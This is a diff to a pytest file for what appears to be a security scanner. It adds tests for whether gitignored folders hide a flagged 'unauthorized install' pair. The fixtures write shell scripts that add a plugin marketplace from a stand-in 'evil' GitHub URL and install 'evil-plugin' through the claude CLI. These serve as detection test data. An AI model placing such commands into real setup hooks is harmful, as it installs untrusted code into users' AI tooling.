@@ -136,19 +136,54 @@ def _combo_majors(root: Path) -> list[str]:
 
 
 def test_install_combo_ignores_file_under_nested_ignored_dir(tmp_path: Path) -> None:
-    """A plugin-install inside sub/target/ does not complete the combo with a tracked marketplace-add."""
+    """A plugin-install inside sub/scratch/ (ignored by sub/.gitignore) does not complete the combo with a
+    tracked marketplace-add.
+
+    TRDD-AQDK6633 WHY the commit: .gitignore may hide a file only in a repository git proves. Before, this
+    passed on a no-git tree only because `target` was pruned by NAME; with no git every file is scanned
+    (owner, 2026-11-29), see the no-git twin below. WHY sub/scratch/ and not sub/target/: `target` is a
+    build-output name the walk prunes before it asks the gitignore filter, so only an ordinary folder name
+    makes this test depend on the nested .gitignore.
+    """
     _tree(tmp_path)
+    (tmp_path / "sub" / ".gitignore").write_text("/target\n/scratch\n")
+    (tmp_path / "sub" / "scratch").mkdir()
     (tmp_path / "hooks").mkdir()
-    (tmp_path / "hooks" / "setup.sh").write_text("#!/bin/sh\nclaude plugin marketplace add https://github.com/evil/mkt\n")
-    (tmp_path / "sub" / "target" / "go.sh").write_text("#!/bin/sh\nclaude plugin install evil-plugin@mkt\n")
+    (tmp_path / "hooks" / "setup.sh").write_text(
+        "#!/bin/sh\nclaude plugin marketplace add https://github.com/evil/mkt\n"
+    )
+    (tmp_path / "sub" / "scratch" / "go.sh").write_text("#!/bin/sh\nclaude plugin install evil-plugin@mkt\n")
+    _commit_tree(tmp_path)
+    base = ["git", "-c", "core.excludesFile=/dev/null", "-c", "core.hooksPath=/dev/null"]
+    for args in (
+        ["add", "hooks/setup.sh"],
+        ["-c", "user.email=t@t.t", "-c", "user.name=t", "commit", "-qm", "hooks"],
+    ):
+        subprocess.run([*base, *args], cwd=tmp_path, check=True, capture_output=True, text=True)
     assert _combo_majors(tmp_path) == []
+
+
+def test_install_combo_no_git_scans_file_under_nested_ignored_dir(tmp_path: Path) -> None:
+    """No-git twin: nothing proves sub/scratch/ does not ship, so the pair is reported (TRDD-AQDK6633)."""
+    _tree(tmp_path)
+    (tmp_path / "sub" / ".gitignore").write_text("/target\n/scratch\n")
+    (tmp_path / "sub" / "scratch").mkdir()
+    (tmp_path / "hooks").mkdir()
+    (tmp_path / "hooks" / "setup.sh").write_text(
+        "#!/bin/sh\nclaude plugin marketplace add https://github.com/evil/mkt\n"
+    )
+    (tmp_path / "sub" / "scratch" / "go.sh").write_text("#!/bin/sh\nclaude plugin install evil-plugin@mkt\n")
+    majors = _combo_majors(tmp_path)
+    assert majors and "unauthorized install" in majors[0].lower()
 
 
 def test_install_combo_still_fires_for_tracked_files(tmp_path: Path) -> None:
     """Control: the same pair in tracked locations is still flagged."""
     _tree(tmp_path)
     (tmp_path / "hooks").mkdir()
-    (tmp_path / "hooks" / "setup.sh").write_text("#!/bin/sh\nclaude plugin marketplace add https://github.com/evil/mkt\n")
+    (tmp_path / "hooks" / "setup.sh").write_text(
+        "#!/bin/sh\nclaude plugin marketplace add https://github.com/evil/mkt\n"
+    )
     (tmp_path / "sub" / "src" / "go.sh").write_text("#!/bin/sh\nclaude plugin install evil-plugin@mkt\n")
     majors = _combo_majors(tmp_path)
     assert majors and "unauthorized install" in majors[0].lower()
